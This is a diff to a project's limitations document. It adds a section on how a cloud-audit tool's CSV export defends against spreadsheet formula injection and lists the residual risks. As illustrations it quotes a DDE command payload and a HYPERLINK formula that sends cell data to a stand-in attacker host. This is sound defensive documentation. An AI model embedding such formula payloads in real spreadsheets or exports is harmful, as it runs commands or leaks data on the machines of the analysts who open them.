@@ -3,7 +3,7 @@
 This document is intentionally honest about what CloudGuard does **not** do.
 It is updated as the project evolves.
 
-## Current state (Phase 4)
+## Current state (Phase 5)
 
 - **Demo mode with simulated data only.** There is no AWS account behind this
   project. Scans run against JSON fixtures that imitate boto3 responses;
@@ -38,6 +38,54 @@ It is updated as the project evolves.
 - **Single scan at a time**, no comparison between scans.
 - Browser support targets current evergreen browsers (native ES modules,
   `CSS.escape`, Clipboard API with a manual-copy fallback).
+
+## Report export (CSV / JSON)
+
+### CSV injection: decision and residual risk
+
+Resource names, security group names and rule descriptions come from the
+audited environment, so whoever controls that environment controls part of
+the report. A cell starting with `=`, `+`, `-` or `@` (or TAB/CR) is run as a
+formula by Excel, LibreOffice and Google Sheets; payloads such as
+`=cmd|'/c calc'!A1` (DDE) or `=HYPERLINK("https://attacker/?"&A1, ...)`
+(data exfiltration on click) would execute on the analyst's machine.
+
+**Decision:** the CSV exporter prefixes any such value with a single quote
+(`'`), the technique recommended by OWASP. It also covers values whose first
+non-blank character is an operator (some importers trim spaces), a leading
+line feed, and the full-width operators U+FF1D/U+FF0B/U+FF0D/U+FF20. It is
+applied to **every** column, so a future check cannot forget it. Every field
+is quoted and written by the standard `csv` module. Tests use real payloads.
+
+Consequences and residual risk:
+
+- **The CSV alters data on purpose.** A value such as `-1` becomes `'-1`.
+  The CSV is for people reading a spreadsheet; the **JSON export keeps the
+  exact, unaltered values** for tools and evidence.
+- **Locale separators.** The protection assumes the file is split on commas.
+  Excel in locales whose list separator is `;` (e.g. pt-BR) opens a comma CSV
+  by double-click as a single column, and a cell boundary could then fall
+  after an embedded `;`, where no prefix was added. To open the report in
+  such a locale, use *Data > From Text/CSV* (comma delimiter, UTF-8), or
+  LibreOffice, which shows an import dialog. A `sep=,` first line was
+  rejected: it is known to make Excel ignore the BOM, which breaks accented
+  text.
+- The neutralization targets spreadsheet formula evaluation only. Any other
+  consumer must treat the report as untrusted input.
+
+### Other export limitations
+
+- **Filtered JSON keeps the scan summary.** When only filtered findings are
+  exported, `summary` (counts and score) still describes the whole scan, the
+  same numbers the dashboard shows; it is not recomputed for the subset.
+- **Export order** follows the Findings table (most severe first), not the
+  order returned by `POST /api/scan`.
+- **No request size limit** on `POST /api/reports/*` beyond the server's
+  defaults. Acceptable for a local, single-user tool; a deployed version
+  would need a body size limit and authentication.
+- The file name timestamp is the export time (UTC), not the scan time; the
+  scan time is inside the file.
+- No PDF or HTML report yet.
 
 ## Security score
 
